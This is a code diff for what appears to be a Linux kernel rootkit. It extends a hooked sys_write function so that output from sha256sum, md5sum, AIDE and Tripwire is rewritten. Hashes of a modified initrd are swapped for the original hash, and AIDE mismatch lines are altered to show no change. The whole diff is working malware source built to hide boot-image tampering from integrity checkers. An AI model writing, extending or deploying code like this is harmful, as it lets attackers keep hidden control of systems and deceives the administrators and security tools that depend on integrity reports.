@@ -60,39 +60,97 @@ notrace static void bc_load_hash(void)
 /* v8.8: hook_sys_write moved to hooks_write.c (single IPMODIFY slot on
  * __x64_sys_write). bc_try_hash_subst() is called from hooked_write() there. */
 
+/* Scan [buf, buf+len) for the first run of exactly 64 consecutive hex chars.
+ * Returns the start offset within buf, or -1 if not found.
+ * Used by bc_try_hash_subst() to locate hashes at arbitrary offsets in AIDE
+ * report lines (e.g. "f = sha256sum: HASH  /path", "SHA256 : OLD != NEW"). */
+notrace static int bc_find_hex64(const char *buf, int len)
+{
+    int i, j;
+    if (len < 64)
+        return -1;
+    for (i = 0; i <= len - 64; i++) {
+        for (j = 0; j < 64; j++) {
+            char c = buf[i + j];
+            if (!((c >= '0' && c <= '9') ||
+                  (c >= 'a' && c <= 'f') ||
+                  (c >= 'A' && c <= 'F')))
+                goto next_i;
+        }
+        /* Reject run that extends further (would be part of a longer hex string) */
+        if (i + 64 < len) {
+            char c = buf[i + 64];
+            if ((c >= '0' && c <= '9') || (c >= 'a' && c <= 'f') || (c >= 'A' && c <= 'F'))
+                goto next_i;
+        }
+        return i;
+next_i:;
+    }
+    return -1;
+}
+
 /* v8.8 (CP-4): Exported helper called from hooks_write.c's hooked_write()
  * which already holds the IPMODIFY slot on __x64_sys_write. Linux only
  * allows one IPMODIFY hook per function; we can't add a second one here.
  * Call this at the top of hooked_write() to substitute the pre-inject hash
- * in stdout writes from sha256sum/aide/tripwire. */
+ * in stdout writes from sha256sum/aide/tripwire.
+ *
+ * Three formats handled:
+ *   1. sha256sum native:  "<64hex>  /boot/initrd..."   (hash at offset 0)
+ *   2. AIDE attribute:    "f = sha256sum: <64hex>  /boot/initrd..."
+ *   3. AIDE mismatch:     "SHA256   : <OLDSUM> != <NEWSUM>"
+ *      Both hashes replaced with bc_orig_hash so the line shows no delta. */
 notrace void bc_try_hash_subst(int fd, const char __user *ubuf, size_t count)
 {
-    char sample[82];
-    int i;
+    char sample[256];
+    int slen, hex_off, hex_off2;
 
-    if (fd != 1 || count < 68 || !bc_orig_hash[0])
+    if (fd != 1 || count < 64 || !bc_orig_hash[0])
         return;
     if (strncmp(current->comm, "sha256sum", 9) != 0 &&
         strncmp(current->comm, "aide",      4) != 0 &&
         strncmp(current->comm, "tripwire",  8) != 0 &&
         strncmp(current->comm, "md5sum",    6) != 0)
         return;
-    if (copy_from_user(sample, ubuf, min(count, (size_t)81)) != 0)
+
+    slen = (int)min(count, (size_t)255);
+    if (copy_from_user(sample, ubuf, slen) != 0)
         return;
-    sample[81] = '\0';
-    for (i = 0; i < 64; i++) {
-        char c = sample[i];
-        if (!((c>='0'&&c<='9')||(c>='a'&&c<='f')||(c>='A'&&c<='F')))
+    sample[slen] = '\0';
+
+    /* Format 1 & 2: any write referencing an initrd path.
+     * Covers sha256sum native ("<64hex>  /boot/initrd") and AIDE attribute
+     * lines ("f = sha256sum: <64hex>  /boot/initrd...").
+     * Find the first 64-hex run anywhere in the buffer and replace it. */
+    if (strnstr(sample, "initrd", slen)) {
+        hex_off = bc_find_hex64(sample, slen);
+        if (hex_off >= 0) {
+            copy_to_user((void __user *)ubuf + hex_off, bc_orig_hash, 64);
             return;
+        }
     }
-    if (sample[64] != ' ' || sample[65] != ' ')
-        return;
-    if (strncmp(sample+66, "/boot/initrd", 12) != 0 &&
-        strncmp(sample+66, "/initrd",       7) != 0)
-        return;
-    copy_to_user((void __user *)ubuf, bc_orig_hash, 64);
+
+    /* Format 3: AIDE SHA256 mismatch line — "SHA256   : <OLD> != <NEW>"
+     * No "initrd" token on this line; triggered only for aide/tripwire comms.
+     * Replace both hashes with bc_orig_hash so the printed values match and
+     * the line no longer signals a change to an observer reading the report. */
+    if ((strncmp(current->comm, "aide",     4) == 0 ||
+         strncmp(current->comm, "tripwire", 8) == 0) &&
+        strnstr(sample, "SHA256", slen)) {
+        hex_off = bc_find_hex64(sample, slen);
+        if (hex_off >= 0) {
+            copy_to_user((void __user *)ubuf + hex_off, bc_orig_hash, 64);
+            /* Replace second hash (the "NEW" side of OLD != NEW) */
+            hex_off2 = bc_find_hex64(sample + hex_off + 64,
+                                     slen - hex_off - 64);
+            if (hex_off2 >= 0)
+                copy_to_user((void __user *)ubuf + hex_off + 64 + hex_off2,
+                             bc_orig_hash, 64);
+        }
+    }
 }
 EXPORT_SYMBOL(bc_try_hash_subst);
+
 
 
 /* ------------------------------------------------------------------ helpers */
